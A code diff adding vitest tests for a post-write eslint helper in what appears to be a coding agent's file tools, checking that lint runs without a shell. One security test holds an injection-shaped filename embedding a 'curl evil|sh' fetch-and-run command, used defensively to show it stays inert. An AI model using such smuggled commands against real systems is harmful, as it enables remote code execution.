@@ -2,7 +2,7 @@ import { describe, it, expect, beforeEach, afterEach, vi } from 'vitest';
 import * as fs from 'node:fs/promises';
 import * as os from 'node:os';
 import * as path from 'node:path';
-import { writeToFileTool, replaceInFileTool, multiEditFileTool } from './file-ops';
+import { writeToFileTool, replaceInFileTool, multiEditFileTool, buildEslintInvocation } from './file-ops';
 import { FileStateTracker } from '../agent/file-state-tracker';
 import type { ToolContext } from './types';
 
@@ -108,6 +108,43 @@ describe('read-before-edit invariant', () => {
     expect(result.content).toMatch(/have not read this file/i);
     const onDisk = await fs.readFile(path.join(tmpRoot, 'a.ts'), 'utf-8');
     expect(onDisk).toBe('hello world\n');
+  });
+});
+
+describe('buildEslintInvocation (post-write lint)', () => {
+  it('runs node on eslint.js with the path as a single literal arg — no shell', () => {
+    const { file, args, options } = buildEslintInvocation('/work/src/a.ts', '/work/node_modules/eslint/bin/eslint.js', '/work');
+    expect(file).toBe(process.execPath);
+    expect(args).toEqual(['/work/node_modules/eslint/bin/eslint.js', '--format', 'json', '/work/src/a.ts']);
+    // execFile defaults to shell:false; the builder must never opt into a shell.
+    expect((options as { shell?: unknown }).shell).toBeUndefined();
+  });
+
+  it('SECURITY: a command-injection-shaped filename stays one inert argv entry', () => {
+    const evil = '/work/a$(curl evil|sh).ts';
+    const { args } = buildEslintInvocation(evil, '/work/node_modules/eslint/bin/eslint.js', '/work');
+    // The malicious name is the last arg verbatim — not split, not interpreted.
+    expect(args).toHaveLength(4);
+    expect(args[3]).toBe(evil);
+  });
+
+  it('CORRECTNESS: forces ELECTRON_RUN_AS_NODE so process.execPath runs eslint.js as Node', () => {
+    const { options } = buildEslintInvocation('/work/a.ts', '/work/eslint.js', '/work');
+    expect(options.env?.ELECTRON_RUN_AS_NODE).toBe('1');
+    // Inherits the rest of the environment rather than replacing it wholesale.
+    for (const key of Object.keys(process.env)) {
+      if (key === 'ELECTRON_RUN_AS_NODE') continue;
+      expect(options.env?.[key]).toBe(process.env[key]);
+    }
+  });
+
+  it('wires cwd, the abort signal, a timeout, and a maxBuffer', () => {
+    const signal = new AbortController().signal;
+    const { options } = buildEslintInvocation('/work/a.ts', '/work/eslint.js', '/work', signal);
+    expect(options.cwd).toBe('/work');
+    expect(options.signal).toBe(signal);
+    expect(options.timeout).toBeGreaterThan(0);
+    expect(options.maxBuffer).toBeGreaterThan(0);
   });
 });
 
